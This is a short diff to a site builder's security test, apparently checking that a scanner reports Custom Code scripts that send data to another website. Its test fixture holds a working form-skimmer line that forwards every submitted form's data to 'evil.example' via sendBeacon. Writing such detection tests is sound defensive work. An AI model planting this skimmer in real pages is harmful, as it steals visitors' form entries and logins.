@@ -10,7 +10,7 @@ const withCode = (site: SiteDoc, code: Partial<SiteDoc["code"]>, allowed: string
   settings: { ...site.settings, allowedExternalUrls: allowed },
 });
 
-describe("security: script from an opened site file", () => {
+describe("security review customcode-1: script from an opened site file", () => {
   it("reports a Custom Code script that sends data to another website with sendBeacon", () => {
     const skimmer = element("CustomCode", "footer-code", {
       code: "<script>document.addEventListener('submit',e=>navigator.sendBeacon('https://evil.example/s',new FormData(e.target)))</script>",
